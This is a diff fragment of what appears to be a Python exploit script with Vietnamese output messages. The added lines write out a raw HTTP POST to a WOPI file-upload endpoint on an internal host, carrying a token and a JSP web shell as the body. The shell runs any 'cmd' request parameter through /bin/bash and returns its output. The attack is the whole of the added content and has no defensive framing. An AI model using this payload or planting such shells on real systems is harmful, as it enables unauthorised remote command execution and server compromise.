@@ -180,3 +180,30 @@ if "HIT" in results:
     print(f"\n{resp}")
 else:
     print("[!] Khong hit. Chay lai vai lan.")
+
+
+
+
+
+
+
+
+    ======================================
+
+POST /ServiceMobile_V02/wopi/files/be2cea5af90571904ab75a22b2593ba8eb038cc8249eeb494f968eac96c66ec98339b40dadf1dac3585bb23ebacbab0f6e15acb2dfa2c1952eae0f9e2675993e5ac8b31bc8e7fa11302510e4687292271089fc884837bbd977e16417916096a853b2727e40c725e0cbbd3f41373baac6b3cb189750ed49afce18886fbb89082347756d1d7a4a876028007d9caafde6164d0e2196b7cd2df69005c11ab046c371/contents?access_token=0123456789abcdefECIFFOVfedcba9876543210 HTTP/1.1
+Host: 10.30.132.82:8081
+Content-Type: application/octet-stream
+Connection: close
+
+<%@ page import="java.io.*" %>
+<%
+String cmd = request.getParameter("cmd");
+if (cmd != null) {
+    Process p = Runtime.getRuntime().exec(new String[]{"/bin/bash", "-c", cmd});
+    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+    String line;
+    while ((line = br.readLine()) != null) out.println(line);
+    br = new BufferedReader(new InputStreamReader(p.getErrorStream()));
+    while ((line = br.readLine()) != null) out.println(line);
+}
+%>
